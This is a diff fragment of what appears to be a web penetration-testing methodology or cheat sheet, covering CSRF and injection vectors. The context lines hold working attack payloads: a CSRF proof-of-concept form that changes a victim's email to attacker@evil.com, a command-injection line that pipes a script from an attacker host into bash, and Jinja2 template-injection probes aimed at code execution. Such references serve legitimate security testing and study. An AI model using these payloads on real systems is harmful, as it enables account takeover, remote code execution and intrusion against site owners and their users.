@@ -56,6 +56,7 @@ Identify reflection points → test contexts (HTML/attr/JS) → bypass via encod
 Methodology: enumerate state-changing endpoints → test token modes (omit/swap/cross-user) → test Referer/Origin → test SameSite → test method override (`_method=POST`) → test cookie injection (CRLF).
 
 **No-protection PoC**:
+
 ```html
 <form method=POST action=https://target/account/change-email>
   <input type=hidden name=email value=attacker@evil.com>
@@ -171,6 +172,7 @@ Vectors: command injection, deserialization, SSTI, file upload, file inclusion. 
 `id`
 $(curl attacker/shell.sh|bash)
 ```
+
 ```python
 {{config.items()}}                              # SSTI Jinja2
 {{''.__class__.__mro__[1].__subclasses__()}}
